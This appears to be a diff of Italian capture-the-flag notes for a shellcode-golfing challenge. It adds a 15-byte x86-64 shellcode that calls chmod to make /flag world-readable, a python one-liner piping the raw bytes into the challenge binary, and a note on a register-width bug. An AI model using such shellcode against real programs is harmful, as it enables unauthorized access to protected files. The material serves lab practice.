@@ -40,11 +40,26 @@ c3            ret
 
 ;13 byte
 
-;mov sil, 4 setta solo il byte basso di rsi, i bit alti restano quello che c'era prima (qui zero, perché l'execve di un ELF statico azzera i registri general-purpose tranne rsp). Fuori da questo contesto controllato l'assunzione può saltare: è il tipo di bug che fa fallire lo shellcode golfing "in the wild".
+;mov sil, 4 setta solo il byte basso di rsi, i bit alti restano quello che c'era prima (qui zero, perché l'execve di un ELF statico azzera i registri general-purpose tranne rsp). Infatti durante il test ho ottenuto chmod("a", 043404); Fuori da questo contesto controllato l'assunzione può saltare: è il tipo di bug che fa fallire lo shellcode golfing "in the wild".
+
+6a 61             push 0x61
+48 89 e7          mov rdi, rsp
+be 04 00 00 00    mov esi, 4
+b0 5a             mov al, 0x5a
+0f 05             syscall
+c3                ret
+
+;15 byte, imposta i permessi del file /flag in maniera più pulita:
+
+$ ls -lrt /flag
+-------r-- 1 root root 58 Dec 24 11:45 /flag
+
+chmod("a", 004)
 
 _Test:
 
 python3 -c 'import sys; sys.stdout.buffer.write(b"\x6a\x61\x48\x89\xe7\x40\xb6\x04\xb0\x5a\x0f\x05\xc3")' | /challenge/byte-budget
+python3 -c 'import sys; sys.stdout.buffer.write(b"\x6a\x61\x48\x89\xe7\xbe\x04\x00\x00\x00\xb0\x5a\x0f\x05\xc3")' | /challenge/byte-budget
 
 section .CONCLUSIONE
 
